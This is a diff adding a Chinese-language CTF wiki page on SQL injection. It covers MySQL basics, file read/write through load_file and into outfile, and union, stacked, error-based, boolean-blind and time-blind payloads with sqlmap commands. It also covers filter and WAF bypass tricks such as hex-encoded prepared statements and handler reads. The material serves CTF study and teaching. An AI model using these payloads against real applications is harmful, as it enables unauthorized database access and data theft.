@@ -1,0 +1,208 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>CTF Wiki · SQL 注入</title>
+<link rel="stylesheet" href="../style.css">
+</head>
+<body class="module-page">
+<div class="container module-page">
+  <h1 class="module-h1">🛡️ CTF Wiki <small>数据库攻击 · 盲注 · 绕过</small></h1>
+
+  <!-- ============ 模块八：SQL 注入 ============ -->
+  <div class="category" id="cat-sql">
+    <div class="category-title">🗄️ SQL 注入 <span class="cat-sub">数据库攻击 · 盲注 · 绕过</span></div>
+
+  <!-- ==================== SQL 基本知识点 ==================== -->
+  <div class="section" id="sql-base">
+    <h2>📘 基本知识点 <span class="cmd">SQL Basics</span></h2>
+    <div class="desc">SQL 注入是因后端未对用户输入过滤，导致输入被拼入 SQL 语句执行。掌握内置函数与 information_schema 是手工注入的基础。</div>
+
+    <div class="sub-h3">🔑 基础要点</div>
+    <ul>
+      <li>库名或表名是数字时需使用反引号，例如表名为 2024：<code>select * from `2024`</code></li>
+      <li>数据库中 <code>#</code> 表示注释，注入时为避免出错尽量使用 <code>%23</code>，此外还可以使用 <code>-- -</code>（杠杠空杠）</li>
+      <li>常用内置函数：<code>user()</code> 当前用户；<code>database()</code> 当前库；<code>version()</code> 当前版本</li>
+      <li><code>order by</code> 常用于确定列数</li>
+    </ul>
+
+    <div class="sub-h3">📂 读写文件</div>
+    <ul>
+      <li><code>load_file()</code>：<code>select load_file("absolute path")</code> 让数据库加载一个文件 <span class="tag-chip">[网鼎杯 2018]Fakebook</span></li>
+      <li><code>into outfile</code> 写文件：<code>select "hello world" into outfile "/var/www/html/a.txt"</code></li>
+    </ul>
+
+    <div class="sub-h3">🔗 常用拼接函数</div>
+    <table class="doc-table">
+      <thead><tr><th>函数</th><th>说明</th><th>示例</th></tr></thead>
+      <tbody>
+        <tr><td><code>concat(str1, str2)</code></td><td>直接拼接</td><td>concat('a','b') = 'ab'</td></tr>
+        <tr><td><code>concat_ws(sep, ...)</code></td><td>指定分隔符拼接</td><td>concat_ws('-','a','b') = 'a-b'</td></tr>
+        <tr><td><code>group_concat(col)</code></td><td>行转列拼接字段值</td><td>把多行结果拼成一行输出</td></tr>
+      </tbody>
+    </table>
+
+    <div class="sub-h3">🔤 字符串处理函数</div>
+    <table class="doc-table">
+      <thead><tr><th>函数</th><th>说明</th></tr></thead>
+      <tbody>
+        <tr><td><code>length()</code></td><td>获取字符串长度</td></tr>
+        <tr><td><code>left(str, num)</code> / <code>right(str, num)</code></td><td>从左/右截取 num 个字符</td></tr>
+        <tr><td><code>substr(str, start, num)</code> / <code>mid(str, start, num)</code></td><td>从 start 位置截取 num 个字符</td></tr>
+        <tr><td><code>ascii()</code> / <code>ord()</code></td><td>取首字符的 ASCII 值</td></tr>
+        <tr><td><code>hex()</code></td><td>编码为十六进制</td></tr>
+      </tbody>
+    </table>
+
+    <div class="sub-h3">📚 information_schema 库中两个重要表</div>
+    <ul>
+      <li><code>information_schema.tables</code>：<code>table_name</code> 表名；<code>table_schema</code> 库名。常搭配 <code>group_concat()</code> 爆出一个库下的表名：
+        <pre>select group_concat(table_name) from information_schema.tables where table_schema='flag'</pre>
+      </li>
+      <li><code>information_schema.columns</code>：<code>table_name</code> 表名；<code>table_schema</code> 库名；<code>column_name</code> 列名。爆出一个表的列名：
+        <pre>select group_concat(column_name) from information_schema.columns where table_name='flag'</pre>
+      </li>
+    </ul>
+
+    <div class="sub-h3">👮 用户权限</div>
+    <p><code>show grants;</code> 查询用户权限：</p>
+    <table class="doc-table">
+      <thead><tr><th>权限</th><th>说明</th></tr></thead>
+      <tbody>
+        <tr><td><code>usage</code></td><td>只能用于数据库登陆，不能执行任何操作</td></tr>
+        <tr><td><code>file</code></td><td>拥有 file 权限才可以执行加载文件相关的操作</td></tr>
+        <tr><td><code>all privileges</code></td><td>所有权限</td></tr>
+      </tbody>
+    </table>
+    <img class="doc-img" src="../images/image1.png" alt="MySQL 权限示例">
+    <div class="img-caption">▲ MySQL 权限查询示例</div>
+  </div>
+
+  <!-- ==================== 注入类型 ==================== -->
+  <div class="section" id="sql-type">
+    <h2>🧩 注入类型 <span class="cmd">Injection Types</span></h2>
+    <div class="desc">根据是否有回显、是否显示报错，选择不同的注入方式。</div>
+
+    <div class="sub-h3">1. Union 查询注入（带回显）</div>
+    <p>适用于有回显位的情况。当数据库中要查询的 id 值不存在，且 union 后面的查询有内容时，会返回 union 后面的内容。</p>
+    <pre>id=-1' union select 1,2,3 %23</pre>
+    <p><span class="tag-chip">[GXYCTF2019]BabySQli</span></p>
+
+    <div class="sub-h3">2. 堆叠注入（带回显）</div>
+    <p>使用分号分隔多条 SQL 语句，相当于批量执行。注意不要遗漏每条语句后面的分号。</p>
+    <pre>id=-1';show databases;select 1,2,3; %23</pre>
+    <p><span class="tag-chip">[SUCTF 2019]EasySQL</span></p>
+
+    <div class="sub-h3">3. 报错注入（无回显但显示报错）</div>
+    <p>适用于不带回显，且前端会显示报错信息的情况。利用函数报错把查询结果带出。</p>
+
+    <div class="sub-h4">① extractvalue</div>
+    <p>功能：用于提取 xml 文档中指定路径的数据。由于 Xpath_string 格式不正确会导致报错。</p>
+    <pre>extractvalue(1, concat(0x7e, (select database())))</pre>
+
+    <div class="sub-h4">② updatexml</div>
+    <p>功能：用于更新 xml 文档中指定路径数据的值。同样因 Xpath_string 格式不正确而报错。</p>
+    <pre>updatexml(1, concat(0x7e, (select database())), 1)</pre>
+
+    <div class="sub-h4">③ exp</div>
+    <p>功能：用于计算自然对数底数 e 的幂。由于溢出会导致报错。</p>
+    <pre>exp(~(select database()))</pre>
+    <div class="warn">⚠️ extractvalue / updatexml 报错回显长度有限（约 32 字符），长内容需用 substr 截取分段读取。</div>
+
+    <div class="sub-h3">4. 布尔盲注（无回显，仅 True / False）</div>
+    <p>页面只返回"正确"或"错误"两种状态，通过构造布尔条件逐字符爆破数据。常用函数：<code>length()</code>、<code>ascii()</code>、<code>substr()</code>、<code>left()</code>。</p>
+
+    <div class="sub-h4">① 判断数据库名长度</div>
+    <pre>id=1' and length(database())=8 %23</pre>
+    <p>页面正常 → 数据库名长度为 8。</p>
+
+    <div class="sub-h4">② 逐字符爆破数据库名（ascii + substr）</div>
+    <pre>id=1' and ascii(substr(database(),1,1))=115 %23   -- s
+id=1' and ascii(substr(database(),2,1))=101 %23   -- e
+id=1' and ascii(substr(database(),3,1))=99 %23    -- c
+id=1' and ascii(substr(database(),4,1))=117 %23   -- u</pre>
+    <p>可用 sqlmap 自动化：<code>sqlmap -u "http://x?id=1*" --technique=B --dbs</code></p>
+
+    <div class="sub-h4">③ 爆破表名</div>
+    <pre>id=1' and ascii(substr((select table_name from information_schema.tables
+where table_schema=database() limit 0,1),1,1))=102 %23   -- f (flag)</pre>
+
+    <div class="sub-h4">④ 爆破字段值</div>
+    <pre>id=1' and ascii(substr((select flag from flag limit 0,1),1,1))=102 %23  -- f</pre>
+    <div class="note">💡 高效爆破脚本：用二分法替代逐 ASCII 累加（O(log n) vs O(n)），减少请求数量。</div>
+
+    <div class="sub-h3">5. 时间盲注（无回显、无报错、无布尔差异）</div>
+    <p>页面没有任何回显差异，通过 <code>sleep()</code> / <code>benchmark()</code> 让查询条件成立时延迟，根据响应时间判断真假。</p>
+
+    <div class="sub-h4">① 判断是否存在注入（条件成立则延迟 5 秒）</div>
+    <pre>id=1' and if(1=1, sleep(5), 0) %23
+id=1' and if(1=2, sleep(5), 0) %23</pre>
+
+    <div class="sub-h4">② 判断数据库名长度</div>
+    <pre>id=1' and if(length(database())=8, sleep(5), 0) %23</pre>
+
+    <div class="sub-h4">③ 逐字符爆破数据库名</div>
+    <pre>id=1' and if(ascii(substr(database(),1,1))=115, sleep(5), 0) %23  -- s</pre>
+
+    <div class="sub-h4">④ 爆破表名</div>
+    <pre>id=1' and if(ascii(substr((select table_name from information_schema.tables
+where table_schema=database() limit 0,1),1,1))=102, sleep(5), 0) %23  -- f</pre>
+
+    <div class="sub-h4">⑤ PostgreSQL 时间盲注（用 pg_sleep）</div>
+    <pre>id=1; SELECT CASE WHEN (1=1) THEN pg_sleep(5) ELSE pg_sleep(0) END --</pre>
+
+    <div class="sub-h4">⑥ MSSQL 时间盲注（用 WAITFOR DELAY）</div>
+    <pre>id=1; IF (1=1) WAITFOR DELAY '0:0:5' --</pre>
+
+    <div class="warn">⚠️ 时间盲注易受网络波动影响，建议延迟 ≥3 秒并多次取平均，避免误判。</div>
+    <div class="note">💡 sqlmap 自动化：<code>sqlmap -u "http://x?id=1*" --technique=T --batch</code></div>
+  </div>
+
+  <!-- ==================== SQL 绕过 ==================== -->
+  <div class="section" id="sql-bypass">
+    <h2>🛡️ 绕过技巧 <span class="cmd">SQL Bypass</span></h2>
+    <div class="desc">当 select、空格、等号等被过滤时，可用以下方法绕过。</div>
+
+    <table class="doc-table">
+      <thead><tr><th>绕过方式</th><th>说明</th><th>示例</th></tr></thead>
+      <tbody>
+        <tr><td>双写绕过</td><td>select 被替换为空</td><td><code>seselectlect</code></td></tr>
+        <tr><td>大小写绕过</td><td>select 被拦截</td><td><code>sEleCt</code></td></tr>
+        <tr><td>注释绕过</td><td>select 被拦截</td><td><code>se/**/lect</code></td></tr>
+        <tr><td>圆括号绕过</td><td>空格被拦截</td><td><code>select(1)from(table)</code> 或 <code>union/**/select(1),(2)</code></td></tr>
+        <tr><td>等号绕过</td><td>= 被过滤</td><td><code>like</code> 替代 <code>=</code></td></tr>
+        <tr><td>十六进制</td><td>非关键字可用 hex</td><td>表名 flag = <code>0x666C6167</code></td></tr>
+      </tbody>
+    </table>
+
+    <div class="sub-h3">📌 等号绕过示例</div>
+    <pre>select group_concat(column_name) from information_schema.columns where table_name like 'flag'</pre>
+
+    <div class="sub-h3">📌 堆叠注入中用预处理 prepare 拆解关键字</div>
+    <pre>set @sql = concat('se', 'lect * from `1919810931114514`;');
+prepare stmt from @sql;
+execute stmt;</pre>
+    <p>set 部分可以很灵活，也可直接换成 16 进制表示：</p>
+    <pre>set @sql = 0x73656C65637420666C61672066726F6D20603139313938313039333131313435313460;
+prepare stmt from @sql;
+execute stmt;</pre>
+    <div class="warn">⚠️ 注意不要遗漏每条语句后面的分号。</div>
+
+    <div class="sub-h3">📌 使用分块传输</div>
+    <p>当 select、from 等被过滤时，可使用 chunked transfer encoding 分块传输绕过 WAF。</p>
+
+    <div class="sub-h3">📌 handler 语句（堆叠注入中替代 select）</div>
+    <p>当 select 被过滤，在堆叠注入类型中可以使用 handler 一行一行读表 <span class="tag-chip">[GYCTF2020]Blacklist</span></p>
+    <pre>handler table_name open;
+handler table_name read first;
+handler table_name read next;
+handler table_name close;</pre>
+  </div>
+
+  </div><!-- /category: SQL 注入 -->
+
+</div>
+<script src="../main.js"></script>
+</body>
+</html>
